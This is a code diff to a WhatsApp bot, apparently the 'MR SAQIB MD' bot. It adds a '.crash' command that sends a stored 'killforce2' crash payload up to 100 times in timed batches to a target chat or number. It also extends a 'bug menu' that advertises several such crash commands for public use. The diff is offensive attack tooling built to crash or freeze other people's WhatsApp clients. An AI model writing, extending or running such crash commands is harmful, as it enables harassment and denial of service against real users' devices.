@@ -1002,6 +1002,22 @@ async function bugmodeCommand(sock, from, msg, isOwner, args = [], botData = nul
     });
 }
 
+async function crashCommand(sock, from, msg, isOwner, args = []) {
+    return await relaySavedInteractivePayload(sock, from, msg, isOwner, args, {
+        payloadPath: KILLFORCE2_PAYLOAD_PATH,
+        label: 'Crash Hard',
+        bannerTitle: 'CRASH HARD (.CRASH / .CARSH)',
+        cmdExample: '.crash',
+        accessNote: 'Public (Default) — .saqibbugowner / .killforce2owner se lock karein',
+        reactEmoji: '💥',
+        defaultCount: 100,
+        maxCount: 100,
+        batchSize: 10,
+        batchDelayMs: 2000,
+        defaultDeliveryMode: 'hard'
+    });
+}
+
 async function killforce2modeCommand(sock, from, msg, isOwner, args = [], botData = null, saveBotData = null, forcedMode = null) {
     return await toggleAccessModeCommand(sock, from, msg, isOwner, args, botData, saveBotData, forcedMode, {
         dataKey: 'killforce2Public',
@@ -1023,6 +1039,7 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
 ┃ 📊 *Live Access Status:*
 ┃ • 🐞 *MINI BUG* (*.bug* / *.safebug* / *.bugmini*) : ${bugStatus} *(Default 5x, max 10)*
 ┃ • ⚡ *ULTRA BUG* (*.killforce2* / *.bugsaqib* / *.saqibbug*) : ${kf2Status} *(Default 50x, har 10 par 2s delay)*
+┃ • 💥 *CRASH HARD* (*.crash* / *.carsh*) : ${kf2Status} *(Default 100x, DelayHardOld)*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
 ╭━━━〔 🐞 *1. MINI BUG (.BUG / .BUGMINI) IN GROUP (GC)* 〕━━━┈⊷
@@ -1071,6 +1088,10 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
 ┃ • *.bugpublic* / *.bugowner* / *.bugmode*
 ┃ • *.killforce2public* / *.killforce2owner* / *.killforce2mode*
 ┃ • *.saqibbugpublic* / *.saqibbugowner* / *.saqibbugmode*
+┃
+┃ 💥 *5. CRASH HARD (.CRASH / .CARSH — DEFAULT 100x):*
+┃ • *.crash*  ya  *.carsh* *(Current chat/GC mein 100x)*
+┃ • *.crash 50*  /  *.crash <number>*  /  *.crash <number> 50*
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 ⚡ *Powered by MR SAQIB MD*`;
 
@@ -1085,6 +1106,7 @@ module.exports = {
     safebugCommand,
     bugmodeCommand,
     killforce2Command,
+    crashCommand,
     killforce2modeCommand,
     bugmenuCommand
 };
